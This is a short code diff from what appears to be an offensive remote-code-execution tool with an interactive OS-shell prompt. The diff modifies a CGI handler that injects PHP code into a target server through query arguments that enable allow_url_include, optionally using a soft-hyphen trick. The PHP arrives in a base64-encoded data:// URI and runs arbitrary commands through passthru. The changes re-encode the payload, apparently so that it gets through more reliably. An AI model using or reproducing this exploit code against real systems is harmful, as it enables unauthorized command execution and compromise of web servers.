@@ -139,7 +139,7 @@ def _create_handler(config, http_client, finding, parts, inject_idx):
 
 def _interactive_loop(handler, logger):
     """Run the interactive os-shell> prompt loop."""
-    logger.info("type 'q' or 'exit' to quit")
+    logger.info("type 'q' or 'x' to quit")
 
     while True:
         try:
@@ -308,10 +308,14 @@ class CgiHandler(BaseRceHandler):
     def execute(self, cmd):
         hex_cmd = cmd.encode().hex()
         php_code = (
-            f'<?php%0Aecho"{self.prefix_marker}";'
+            f'<?php echo"{self.prefix_marker}";'
             f'passthru(hex2bin("{hex_cmd}"));'
             f'echo"{self.suffix_marker}";//')
-        data_uri = f'data://text/plain,{php_code}'
+        b64 = base64.b64encode(php_code.encode()).decode()
+        safe_b64 = (b64.replace('+', '%2B')
+                       .replace('/', '%2F')
+                       .replace('=', '%3D'))
+        data_uri = f'data://text/plain%3bbase64,{safe_b64}'
 
         d = '%ADd' if self.soft_hyphen else '-d'
         query = (f'{d}+allow_url_include%3d1+'
